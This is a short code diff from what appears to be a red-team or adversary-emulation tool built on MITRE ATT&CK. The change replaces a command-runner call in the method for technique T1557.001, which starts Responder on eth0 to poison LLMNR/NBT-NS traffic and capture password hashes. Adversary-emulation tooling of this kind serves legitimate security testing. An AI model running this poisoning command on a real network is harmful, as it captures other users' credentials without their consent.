@@ -656,7 +656,7 @@ class MITREAttack:
 
     def T1557_001_llmnr_nbt_ns(self, target):
         self.log(f"[*] T1557.001: LLMNR/NBT-NS poisoning check on {target}")
-        output = self.run_command(
+        output = safe_exec.sh_text(
             "responder -I eth0 -wrf 2>/dev/null & echo 'Responder started - check for captured hashes' || echo 'Responder not available'",
             timeout=10)
         self.results['T1557_001'] = output
